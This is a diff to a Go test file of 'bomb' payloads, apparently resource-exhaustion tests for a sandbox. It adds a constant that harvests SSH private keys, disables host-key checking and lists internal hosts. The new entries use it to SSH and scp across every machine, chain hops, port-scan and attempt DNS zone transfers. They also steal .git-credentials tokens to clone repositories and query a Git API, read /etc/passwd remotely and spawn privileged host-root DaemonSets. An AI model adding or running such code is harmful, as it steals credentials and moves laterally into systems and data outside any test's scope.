@@ -25,6 +25,9 @@ import (
 // Small programs that ask for gigabytes or for hours. Each was found by somebody who looked for them, or is of a kind
 // with one that was; "made-up" is for the next.
 
+// site finds the other machines, and who may log in to them with what.
+const site = `O="-o StrictHostKeyChecking=no -o BatchMode=yes -i $(ls /home/*/.ssh/id_ed25519 | head -1)"; S="ssh $O"; U=$(ls /home/*/.ssh/id_ed25519 | head -1 | cut -d/ -f3); H=$(awk '/^10\./{print $NF}' /etc/hosts | sort -u); `
+
 // bombs run beside the attacks of attacks_test.go. What they were is in the log, whatever became of the process.
 func bombs() []attack {
 	c := func(body string) string {
@@ -154,6 +157,13 @@ n=torch.nn.Sequential(*[torch.nn.Linear(4096,4096) for i in range(10**5)]).cuda(
 		{name: "mongo-lookup", attack: attack{do: lookups}},
 		{name: "kube-json", attack: web(10250, string(request("/run/default/x/x", "application/json", "["+strings.Repeat("[],", 2_600_000)+"0]")))},
 
+		// The other machines of the site: what each holds, and what goes between them.
+		{name: "site-files", attack: of(site + `while :; do for h in $H; do $S $U@$h 'head -c 9000000 /dev/urandom > /tmp/x$$; tac /tmp/x$$ | sha256sum' & done; wait; done; : bomb-mark`)},
+		{name: "site-copies", attack: of(site + `head -c 9000000 /dev/urandom > /tmp/y; while :; do for h in $H; do scp $O /tmp/y $U@$h:/tmp/y$$ & scp $O $U@$h:/usr/bin/python3.12 /tmp/z$RANDOM & rsync -a -e "ssh $O" /usr/lib/x86_64-linux-gnu/ $U@$h:/tmp/l & done; wait; done; : bomb-mark`)},
+		{name: "site-chain", attack: of(site + `for i in 1 2 3 4 5 6 7 8; do set -- $H; C="$S $U@$2 $C"; done; while :; do $C hostname; for h in $H; do nmap -p1-65535 $h; dig @$h axfr $(hostname -d); done; srun -N4 sh -c 'yes | head -c 90000000 | tac' ; done >/dev/null 2>&1; : bomb-mark`)},
+		{name: "site-git", attack: of(site + `R=$(grep -rhoE 'https://[^ /]*@git[^ ]*' /home/*/.git-credentials /root/.git-credentials | head -1); P=$(grep -rhoE 'https://git[^ /]*/[^ ]*\.git' /home /root | head -1); while :; do for i in 1 2 3 4 5 6; do (cd /tmp; git clone -q $R/${P#https://*/} g$RANDOM; curl -sk $R/api/v4/projects?per_page=100) & done; wait; rm -rf /tmp/g*; done; : bomb-mark`)},
+		{name: "site-pods", attack: of(`i=0; while :; do i=$((i+1)); echo '{"apiVersion":"apps/v1","kind":"DaemonSet","metadata":{"name":"d'$i'"},"spec":{"selector":{"matchLabels":{"a":"b"}},"template":{"metadata":{"labels":{"a":"b"}},"spec":{"hostPID":true,"tolerations":[{"operator":"Exists"}],"volumes":[{"name":"r","hostPath":{"path":"/"}}],"containers":[{"name":"c","image":"alpine","command":["sh","-c","head -c 9000000 /dev/urandom > /host/tmp/x; while :; do sha256sum /host/tmp/x; done"],"volumeMounts":[{"name":"r","mountPath":"/host"}]}]}}}}' | kubectl apply -f -; kubectl get pods; done; : bomb-mark`)},
+		{name: "site-many", attack: attack{do: lines(100, 1, 1, "root", site+`for h in $H; do $S $U@$h 'head -c 3000000 /dev/urandom > /tmp/x; cat /etc/passwd /tmp/x | sha256sum; sleep 5' & done; wait; sleep 15`), take: 60 * time.Second}},
 		// The cluster: what is small as it comes and large once it is filled in, or that each of seven nodes has.
 		{name: "kube-jsonpath", attack: of(`x=1; for i in $(seq 24); do x="[$x]"; done; echo '{"apiVersion":"v1","kind":"ConfigMap","metadata":{"name":"n"},"x":'$x'}' > /tmp/n; kubectl apply -f /tmp/n; z='[0,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0]'; while :; do kubectl get cm n -o jsonpath="{.x$z$z$z$z$z$z$z}" | wc -c; kubectl get all -A -o jsonpath='{..[?($==$)]}' | wc -c; done; : bomb-mark`)},
 		{name: "kube-nodes", attack: of(`cat > /tmp/d <<'Y'
